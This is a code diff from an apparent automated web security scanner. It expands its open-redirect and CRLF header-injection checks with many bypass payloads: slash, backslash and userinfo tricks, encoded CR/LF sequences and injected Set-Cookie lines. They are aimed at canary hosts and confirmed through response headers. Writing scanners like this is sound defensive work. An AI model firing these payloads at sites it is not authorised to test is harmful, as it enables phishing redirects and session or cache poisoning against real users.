@@ -2776,35 +2776,96 @@ class ActiveAuditor:
 
     # -- open redirect -------------------------------------------------------
     async def _open_redirect(self, ip: InsertionPoint, base: Response) -> list[WebFinding]:
+        """Open redirect — many scheme / slash / encoding / whitelist-bypass vectors, each CONFIRMED by
+        RESOLVING the response Location (or a client-side redirect target) and requiring its HOST to be
+        the attacker host. Host-based confirmation is reflection-proof: a same-origin Location that
+        merely echoes our payload inside a query parameter has host != attacker, so it cannot
+        false-positive (the old substring check `mark in loc` did)."""
         if ip.kind not in ("query", "body"):
             return []
-        looks_urlish = str(ip.original).startswith(("http", "/")) or ip.name.lower() in _REDIRECT_PARAMS
+        looks_urlish = (str(ip.original).startswith(("http", "//", "/", "\\"))
+                        or ip.name.lower() in _REDIRECT_PARAMS)
         if not looks_urlish:
             return []
-        mark = "agentic-oredir.example"
-        for payload in (f"https://{mark}/", f"//{mark}/", f"https:/{mark}"):
+        host = f"or{self._canary()}.example.com"            # unique attacker host (never natural)
+        th = _url.urlsplit(ip.base.url).hostname or "target.example"
+        vectors = [
+            f"https://{host}/",                 # absolute
+            f"//{host}/",                       # scheme-relative
+            f"https:/{host}",                   # missing-slash (browsers normalise)
+            f"https:{host}",                    # scheme-colon
+            f"/\\{host}/",                      # backslash -> //
+            f"\\/\\/{host}/",                   # mixed slashes
+            f"////{host}/",                     # extra slashes
+            f"https://{th}@{host}/",            # userinfo-confusion (real host is the attacker)
+            f"https://{host}%23{th}/",          # encoded-fragment (#target ignored, host=attacker)
+            f"https://{host}%2f{th}/",          # path confusion
+            f"/%2f%2f{host}/",                  # encoded scheme-relative
+            f"/%5c%5c{host}/",                  # encoded backslashes
+            f"https:%2f%2f{host}/",             # encoded slashes after scheme
+            f"http://{host}/",                  # plain http
+        ]
+        client_re = re.compile(
+            rf'(?:\burl\s*=|location\.(?:href|replace\s*\()|window\.location\s*=|'
+            rf'<meta[^>]+http-equiv=["\']?refresh[^>]+url=)\s*["\']?\s*(?:https?:)?(?:\\?/){{2}}'
+            rf'{re.escape(host)}', re.I)
+        for payload in vectors:
             r = await self.client.send(ip.mutate(payload))
+            if self._blocked(r):
+                continue
             loc = (r.headers or {}).get("location", "") or (r.headers or {}).get("Location", "")
-            if mark in loc:
+            if loc:
+                dest = _url.urljoin(ip.base.url, loc.replace("\\", "/"))
+                if (_url.urlsplit(dest).hostname or "").lower() == host:
+                    return [WebFinding("open_redirect", "medium", ip.base.url, ip.name,
+                            f"open redirect: payload {payload!r} -> Location resolves OFF-SITE to {host} "
+                            f"(Location: {loc[:90]}).", "location-header", 0.9, verified=True)]
+            if client_re.search(r.text or ""):
                 return [WebFinding("open_redirect", "medium", ip.base.url, ip.name,
-                        f"open redirect: {payload} -> Location: {loc[:90]}", "location-header", 0.85, verified=True)]
-            if re.search(rf'(?:url=|location\.href\s*=|window\.location\s*=)\s*["\']?https?://{re.escape(mark)}',
-                         r.text or "", re.I):
-                return [WebFinding("open_redirect", "medium", ip.base.url, ip.name,
-                        f"open redirect via client-side redirect to {mark}", "body-redirect", 0.7, verified=True)]
+                        f"open redirect (client-side): payload {payload!r} drives a JS/meta redirect to "
+                        f"{host}.", "client-redirect", 0.75, verified=True)]
         return []
 
-    # -- CRLF / HTTP response header injection --------------------------------
+    # -- CRLF / HTTP response header injection & response splitting -----------
     async def _crlf(self, ip: InsertionPoint, base: Response) -> list[WebFinding]:
-        if ip.kind not in self.HEAVY_KINDS:
+        """CRLF / HTTP response-header injection & response splitting. Fires MANY CR/LF encodings
+        (raw, %0d%0a, %0a, %0D%0A, double-url %250d%250a, overlong-UTF8, %u000d%u000a) that inject a
+        UNIQUE canary header or Set-Cookie, and confirms ONLY when the canary lands in the RESPONSE
+        HEADER block (never the body — reflection-proof). The canary name/value make a natural header
+        collision impossible, so this cannot false-positive on a pre-existing header."""
+        if ip.kind not in self.HEAVY_KINDS + ("header", "cookie"):
             return []
-        for payload in ("%0d%0aX-Agentic-Crlf: 1", "\r\nX-Agentic-Crlf: 1",
-                        "%E5%98%8A%E5%98%8DX-Agentic-Crlf: 1"):
-            r = await self.client.send(ip.mutate(ip.original + payload))
-            if any(k.lower() == "x-agentic-crlf" for k in (r.headers or {})):
+        can = self._canary()
+        hname = f"x-crlf-{can}"                       # unique, lowercase (httpx header keys are lower)
+        hval = f"inj{can}"
+        seps = ["%0d%0a", "%0a", "\r\n", "\n", "%0D%0A", "%250d%250a",
+                "%25%30%64%25%30%61", "%E5%98%8A%E5%98%8D", "%u000d%u000a", "čĊ"]
+        injections = [f"{s}{hname}: {hval}" for s in seps]
+        injections += [f"{s}Set-Cookie: crlf{can}=1" for s in ("%0d%0a", "%0a", "\r\n")]
+        for payload in injections:
+            # Encode the single space in "name: value" so the request line is not mangled; keep the
+            # pre-encoded CR/LF verbatim by splicing raw into the query (mutate would re-encode '%').
+            safe = payload.replace(" ", "%20")
+            if ip.kind == "query":
+                req = self._raw_query_req(ip, _url.quote(str(ip.original), safe="") + safe)
+            else:
+                req = ip.mutate(str(ip.original) + payload, mode="replace")
+            try:
+                r = await self.client.send(req)
+            except Exception:
+                continue
+            hdrs = r.headers or {}
+            for k, v in hdrs.items():
+                if k.lower() == hname and can in str(v):
+                    return [WebFinding("crlf", "high", ip.base.url, ip.name,
+                            f"CRLF HTTP response-header injection: payload {payload!r} made the server emit "
+                            f"'{hname}: {str(v)[:40]}' (reflection-proof — present in the RESPONSE HEADERS).",
+                            "crlf-header", 0.95, verified=True)]
+            sc = hdrs.get("set-cookie", "") or hdrs.get("Set-Cookie", "")
+            if f"crlf{can}=1" in str(sc):
                 return [WebFinding("crlf", "high", ip.base.url, ip.name,
-                        "HTTP response-header injection (CRLF): an injected header reached the response.",
-                        "crlf", 0.9, verified=True)]
+                        f"CRLF injection: attacker-controlled Set-Cookie injected via {payload!r} "
+                        f"(session fixation / cache). Set-Cookie: {str(sc)[:60]}", "crlf-setcookie", 0.95, verified=True)]
         return []
 
     # -- SSRF (in-band metadata/internal/proto + blind/redirect OAST) --------
